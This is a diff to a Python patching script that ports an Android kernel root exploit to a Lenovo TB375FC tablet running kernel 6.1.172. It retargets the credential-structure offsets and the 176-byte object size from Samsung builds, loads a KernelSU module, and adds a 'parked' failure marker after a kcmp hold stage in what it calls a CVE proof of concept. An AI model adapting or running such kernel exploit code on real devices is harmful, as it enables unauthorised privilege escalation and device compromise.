@@ -48,12 +48,26 @@ rep('build_fixed(buf, cred + 0x3e, value);', 'build_fixed(buf, cred + 0x36, valu
 rep('build_fixed(buf, cred + 0x42, value);', 'build_fixed(buf, cred + 0x3a, value);')
 rep('build_fixed(buf, cred + 0x46, value);', 'build_fixed(buf, cred + 0x3e, value);')
 rep('s26u_profile_init();', 'lenovo_profile_init();')
+rep('/* Derived by poc/99491/derive_s26u.py from out/s26ultra. */',
+    '/* Lenovo TB375FC 6.1.172 kernel constants (see lenovo_constants.h). */')
 # debug-only paths: report Lenovo cred size (176) instead of S25 (184)
 rep('if (!strstr(line, "bytes_req=184"))', 'if (!strstr(line, "bytes_req=176"))')
 rep('if (strstr(tl, "bytes_req=184") ||\n                        strstr(tl, "bytes_req=1592") ||',
     'if (strstr(tl, "bytes_req=176") ||\n                        strstr(tl, "bytes_req=1608") ||')
 rep('if (u64(rd, i2 + 16) != 184ULL &&\n                            u64(rd, i2 + 16) != 216ULL)',
     'if (u64(rd, i2 + 16) != 176ULL &&\n                            u64(rd, i2 + 16) != 216ULL)')
+
+# PARKED protection: mark fatal failures after the kcmp hold stage.
+rep('int ksu_load_module_child(void);\nextern unsigned long long g_slide;',
+    'int ksu_load_module_child(void);\nvoid lenovo_mark_parked(void);\nextern unsigned long long g_slide;\n\n'
+    '/* Set once a kcmp hold succeeded and the victim is being used.  Any later\n'
+    ' * failure is fatal for this boot and is marked via CVE_PARKED_FILE. */\n'
+    'static int g_kcmp_armed;')
+rep('        if (getenv("TEXTDUMP")) {\n            FILE *tf;',
+    '        g_kcmp_armed = 1;\n        if (getenv("TEXTDUMP")) {\n            FILE *tf;')
+rep('    if (r != 0)\n        printf("ROOT FAIL\\n");',
+    '    if (r != 0) {\n        if (g_kcmp_armed)\n            lenovo_mark_parked();\n'
+    '        printf("ROOT FAIL\\n");\n    }')
 
 out.write_text(src, encoding="utf-8")
 print("wrote", out, len(src), "bytes")
